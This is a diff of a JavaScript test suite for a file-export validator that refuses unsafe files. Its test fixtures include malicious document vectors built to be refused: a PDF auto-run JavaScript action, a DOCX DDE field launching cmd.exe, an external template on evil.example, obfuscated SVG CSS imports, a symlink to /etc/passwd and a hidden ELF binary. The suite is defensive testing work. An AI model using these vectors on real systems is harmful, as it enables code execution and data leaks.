@@ -8,7 +8,10 @@ const KIT = path.resolve(__dirname, '..', 'local-worker');
 const bp = require(path.join(KIT, 'binary-policy.js'));
 const PROTECTED = /^PROTECTED='(.*)'$/m.exec(fs.readFileSync(path.join(KIT, 'finish.sh'), 'utf8'))[1];
 const ALLOWED = ['docs/evidence/t1/*', 'src/frontend/assets/*', 'tests/ops/*'];
-const cls = (p, b, allowed = ALLOWED) => bp.classify(p, b, { allowed, protectedRe: PROTECTED });
+// parser tests enable every type (defence in depth behind the staged switch); the staged policy itself is tested with strict() below
+const ALL = [...bp.ENABLED_TYPES, 'pdf', 'svg', 'ooxml'];
+const cls = (p, b, allowed = ALLOWED) => bp.classify(p, b, { allowed, protectedRe: PROTECTED, enabled: ALL });
+const strict = (p, b) => bp.classify(p, b, { allowed: ALLOWED, protectedRe: PROTECTED });
 const ok = (p, b) => { const r = cls(p, b); assert.equal(r.ok, true, `${p}: ${r.reason}`); };
 const bad = (p, b, re, allowed) => { const r = cls(p, b, allowed); assert.equal(r.ok, false, `${p} must be refused`); assert.match(r.reason, re, r.reason); };
 
@@ -144,7 +147,7 @@ const commit = (d) => git(d, 'commit', '-q', '-m', 'work');
 function run(mutate, expectOk, re) { const f = fixture(); mutate(f.d, f); commit(f.d); const r = fin(f); if (expectOk) assert.equal(r.status, 0, r.stderr); else { assert.equal(r.status, 1, r.stdout + r.stderr); assert.match(r.stderr, re); assert.ok(!fs.existsSync(f.transfer) || !fs.readdirSync(f.transfer).length, 'nothing exported'); } return r; }
 
 test('finish: the six LW-M12-style PNGs plus text and an allowed modification are exported', () => {
-  const r = run((d) => { for (let i = 1; i <= 6; i++) put(d, `docs/evidence/t1/M-A/P4/png/s${i}.png`, png({ w: 320, h: 200, noise: true })); put(d, 'tests/ops/a.test.js', 'ok\n'); put(d, 'docs/evidence/t1/old.png', png({ w: 9, h: 9 })); put(d, 'docs/evidence/t1/doc.docx', docx()); }, true);
+  const r = run((d) => { for (let i = 1; i <= 6; i++) put(d, `docs/evidence/t1/M-A/P4/png/s${i}.png`, png({ w: 320, h: 200, noise: true })); put(d, 'tests/ops/a.test.js', 'ok\n'); put(d, 'docs/evidence/t1/old.png', png({ w: 9, h: 9 })); }, true);
   assert.match(r.stdout, /EXPORTED bundle=/);
 });
 for (const [name, mutate, re] of [
@@ -155,8 +158,8 @@ for (const [name, mutate, re] of [
   ['NUL-bearing script', (d) => put(d, 'tests/ops/b.test.js', Buffer.from([0, 1, 2, 0, 255, 0])), /file type not allowed/],
   ['zip archive', (d) => put(d, 'docs/evidence/t1/a.zip', docx()), /file type not allowed/],
   ['macro-enabled office file', (d) => put(d, 'docs/evidence/t1/a.docm', docx()), /file type not allowed/],
-  ['docx with vbaProject.bin', (d) => put(d, 'docs/evidence/t1/a.docx', docx([['word/vbaProject.bin', Buffer.from('x')]])), /forbidden part/],
-  ['svg with script (git sees text)', (d) => put(d, 'docs/evidence/t1/a.svg', svg('<script>1</script>')), /active element/],
+  ['docx with vbaProject.bin', (d) => put(d, 'docs/evidence/t1/a.docx', docx([['word/vbaProject.bin', Buffer.from('x')]])), /not yet hardened/],
+  ['svg with script (git sees text)', (d) => put(d, 'docs/evidence/t1/a.svg', svg('<script>1</script>')), /not yet hardened/],
   ['executable mode on a png', (d) => put(d, 'docs/evidence/t1/a.png', png(), 0o755), /mode|100755/],
   ['symlink named png', (d) => { fs.mkdirSync(path.join(d, 'docs/evidence/t1'), { recursive: true }); fs.symlinkSync('/etc/passwd', path.join(d, 'docs/evidence/t1/a.png')); git(d, 'add', '.'); }, /symlink/],
   ['truncated png', (d) => put(d, 'docs/evidence/t1/a.png', png().subarray(0, 50)), /PNG/],
@@ -199,7 +202,7 @@ test('remediation refuses: wrong hash, dirty tree, PNGs differing from the prese
 
 // ---- findings of the independent review (H2 H3 H4 M1 M2 M3 M5 and the lows)
 test('PNG: benign ancillary chunks of screenshot tools are accepted; every decoded text chunk is credential-scanned; data after zlib ends is refused', () => {
-  const prof = zlib.deflateSync(Buffer.alloc(200, 1)); const ok1 = png({ extra: [chunk('sRGB', Buffer.from([0])), chunk('gAMA', Buffer.alloc(4)), chunk('cHRM', Buffer.alloc(32)), chunk('pHYs', Buffer.alloc(9)), chunk('tIME', Buffer.alloc(7)), chunk('sBIT', Buffer.from([8, 8, 8, 8])),
+  const rawProf = Buffer.alloc(200, 1); rawProf.write('acsp', 36, 'latin1'); const prof = zlib.deflateSync(rawProf); const ok1 = png({ extra: [chunk('sRGB', Buffer.from([0])), chunk('gAMA', Buffer.alloc(4)), chunk('cHRM', Buffer.alloc(32)), chunk('pHYs', Buffer.alloc(9)), chunk('tIME', Buffer.alloc(7)), chunk('sBIT', Buffer.from([8, 8, 8, 8])),
     chunk('eXIf', Buffer.from([0x49, 0x49, 0x2a, 0, 8, 0, 0, 0])), chunk('iCCP', Buffer.concat([Buffer.from('sRGB profile\0\0'), prof])), chunk('tEXt', Buffer.from('Comment\0hello')), chunk('zTXt', Buffer.concat([Buffer.from('Title\0\0'), zlib.deflateSync(Buffer.from('hi'))])), chunk('iTXt', Buffer.from('Author\0\0\0\0\0Jane'))] });
   ok('docs/evidence/t1/ok.png', ok1);
   bad('docs/evidence/t1/a.png', png({ extra: [chunk('zTXt', Buffer.concat([Buffer.from('Title\0\0'), zlib.deflateSync(Buffer.from('ghp_' + 'f'.repeat(36)))]))] }), /credential/);
@@ -274,4 +277,36 @@ test('remediation: files arrive on stdin (no curl/network in WSL); the PNG count
   r = spawnSync('bash', args, { encoding: 'utf8', env, input: payload }); assert.equal(r.status, 0, r.stderr + r.stdout); assert.match(r.stdout, /EXPORTED bundle=/); assert.match(r.stdout, /ACCEPTED docs\/evidence\/t1\/png\/s1\.png png/);
   const g = fixture(); fs.writeFileSync(path.join(g.root, 'kit/finish.sh'), old); put(g.d, 'docs/evidence/t1/png/s1.png', png()); commit(g.d); const fs1 = git(g.d, 'rev-parse', 'HEAD'); git(g.d, 'branch', 'backup/full'); put(g.d, 'docs/evidence/t1/png/s2.png', png({ badCrc: true })); commit(g.d); git(g.d, 'branch', '-f', 'backup/full');
   r = spawnSync('bash', args, { encoding: 'utf8', env: { ...env, HOME: g.t, HASM_ROOT: g.root, HEAD_PREFIX: fs1.slice(0, 8), EXPECT_PNG: '2' }, input: payload }); assert.equal(r.status, 1); assert.match(r.stderr + r.stdout, /per-file policy report/); assert.match(r.stdout, /REFUSED docs\/evidence\/t1\/png\/s2\.png: PNG: bad chunk CRC/);
+});
+
+// ---- second review: N1 whole-blob classification, staged rollout, cheap lows
+const ELFX = Buffer.concat([Buffer.from([0x7f, 0x45, 0x4c, 0x46, 2, 1, 1, 0]), Buffer.alloc(300, 0x41)]);
+test('staged rollout: ENABLED_TYPES is pinned; pdf, ooxml and svg are refused fail closed with the staged reason, even when the content is perfectly valid', () => {
+  assert.deepEqual([...bp.ENABLED_TYPES], ['png', 'jpeg', 'gif', 'webp', 'ico', 'woff', 'woff2', 'sfnt']); assert.ok(Object.isFrozen(bp.ENABLED_TYPES));
+  assert.match(bp.STAGED_REASON, /allowed in principle by owner decision 2026-12-14 but its validator is not yet hardened: refused \(fail closed\)/);
+  for (const [p, b] of [['a.pdf', pdf()], ['a.docx', docx()], ['a.xlsx', docx()], ['a.pptx', docx()], ['a.dotx', docx()], ['a.xltx', docx()], ['a.potx', docx()], ['a.svg', svg()]]) { const r = strict(`docs/evidence/t1/${p}`, b); assert.equal(r.ok, false, p); assert.equal(r.reason, bp.STAGED_REASON, p); }
+  for (const [p, b] of [['a.png', png()], ['a.jpg', jpeg()], ['a.gif', gif()], ['a.webp', webp()], ['a.ico', ico()], ['a.woff', woff()], ['a.ttf', ttf()], ['a.otf', ttf([0x4f, 0x54, 0x54, 0x4f])]]) { const r = strict(`docs/evidence/t1/${p}`, b); assert.equal(r.ok, true, `${p}: ${r.reason}`); }
+});
+test('staged rollout: every reviewer bypass of the disabled validators is refused (by the switch, and where cheap by the parser too)', () => {
+  const stream = (dict, data) => Buffer.concat([Buffer.from(`%PDF-1.5\n4 0 obj\n<< ${dict} >>\nstream\n`), data, Buffer.from('\nendstream\nendobj\n%%EOF\n')]); const f1 = zlib.deflateSync(Buffer.from('<< /OpenAction << /S /JavaScript /JS (x) >> >>'));
+  const T = 'http://schemas.openxmlformats.org/officeDocument/2006/relationships/'; const rel = (a) => docx([], RELS(`<Relationship ${a}/>`));
+  const vectors = [['a.pdf', stream('/Filter 5 0 R /Length 1', f1)], ['a.pdf', stream('/F 5 0 R /Length 1', f1)], ['a.pdf', Buffer.from('%PDF-1.5\n4 0 obj\n<< /Length 1 >>%c\nstream\nx\nendstream\n%%EOF\n')], ['a.pdf', stream('/Filter /FlateDecode /DecodeParms 7 0 R /Length 1', f1)],
+    ['a.pdf', Buffer.from('%PDF-1.5\n<< /Subtype /FileAttachment /EF << /F 3 0 R >> >>\n%%EOF\n')],
+    ['a.docx', rel(`Id="x" Type="${T}attachedTemplate" TargetMode="External" Target="https://evil.example/t.dotm" type="${T}hyperlink"`)], ['a.docx', rel(`Id="x" Type="${T}image" TargetMode="External" targetMode="Internal" Target="\\\\\\\\h\\\\s\\\\i.png"`)],
+    ['a.docx', zip([['[Content_Types].xml', CT], ['word/document.xml', Buffer.from(`<w:document xmlns:w="x"><w:fldSimple w:instr='DDEAUTO c:\\windows\\system32\\cmd.exe "/c calc"'/></w:document>`)]])],
+    ['a.svg', Buffer.from('<svg xmlns="http://www.w3.org/2000/svg"><style>@\\69mport "https://e/x.css";</style></svg>')], ['a.svg', Buffer.from('<svg xmlns="http://www.w3.org/2000/svg"><rect style="fill:u\\72l(https://e/x)"/></svg>')], ['a.svg', Buffer.from('<svg xmlns="http://www.w3.org/2000/svg"><rect style="background:image-set(\'https://e/x\' 1x)"/></svg>')]];
+  for (const [p, b] of vectors) { const r = strict(`docs/evidence/t1/${p}`, b); assert.equal(r.ok, false, p); assert.equal(r.reason, bp.STAGED_REASON); }
+});
+test('N1: classification looks at the WHOLE blob: an ELF after 8000 text bytes, random no-NUL data and invalid UTF-8 are refused; valid UTF-8 text passes', () => {
+  const tail = Buffer.concat([Buffer.alloc(8000, 0x41), ELFX]); const noNul = crypto.randomBytes(4000).map((x) => (x === 0 ? 1 : x));
+  run((d) => put(d, 'docs/evidence/t1/notes.txt', tail), false, /notes\.txt/); run((d) => put(d, 'docs/evidence/t1/data.dat', noNul), false, /data\.dat.*unknown or disallowed/);
+  run((d) => put(d, 'docs/evidence/t1/latin1.txt', Buffer.from([0x63, 0x61, 0x66, 0xe9, 0x0a])), false, /latin1\.txt/); run((d) => put(d, 'docs/evidence/t1/ctl.txt', Buffer.from('a\x01b\n')), false, /ctl\.txt/);
+  run((d) => { put(d, 'docs/evidence/t1/ok.txt', Buffer.from('caf\u00e9 \u0627\u0644\u0639\u0631\u0628\u064a\u0629\ttab\r\nline\n')); put(d, 'tests/ops/a.test.js', 'x\n'); put(d, 'docs/evidence/t1/run.sh', '#!/bin/sh\necho ok\n'); }, true);
+  const f = fixture(); put(f.d, 'docs/evidence/t1/notes.txt', tail); commit(f.d); const r = fin(f); assert.equal(r.status, 1); assert.match(r.stderr, /notes\.txt/);
+});
+test('lows: iCCP needs the acsp signature; GIF comment and plain-text extensions and JPEG COM are capped', () => {
+  const noAcsp = zlib.deflateSync(Buffer.alloc(200, 1)); bad('docs/evidence/t1/a.png', png({ extra: [chunk('iCCP', Buffer.concat([Buffer.from('p\0\0'), noAcsp]))] }), /no acsp/);
+  const big = Buffer.concat([Buffer.from('GIF89a'), Buffer.from([1, 0, 1, 0, 0, 0, 0, 0x21, 0xfe]), ...Array(5).fill(Buffer.concat([Buffer.from([255]), Buffer.alloc(255, 0x41)])), Buffer.from([0]), Buffer.from([0x2c, 0, 0, 0, 0, 1, 0, 1, 0, 0, 2, 2, 0x44, 1, 0, 0x3b])]);
+  bad('docs/evidence/t1/a.gif', big, /over 1 KiB/); bad('docs/evidence/t1/a.gif', Buffer.concat([Buffer.from('GIF89a'), Buffer.from([1, 0, 1, 0, 0, 0, 0, 0x21, 0x01, 0]), Buffer.from([0x2c, 0, 0, 0, 0, 1, 0, 1, 0, 0, 2, 2, 0x44, 1, 0, 0x3b])]), /plain-text/);
+  const com = Buffer.concat([Buffer.from([0xff, 0xd8, 0xff, 0xfe, 0x08, 0x00]), Buffer.alloc(2046, 0x41), jpeg().subarray(3)]); bad('docs/evidence/t1/a.jpg', com, /COM segment over 1 KiB/);
 });
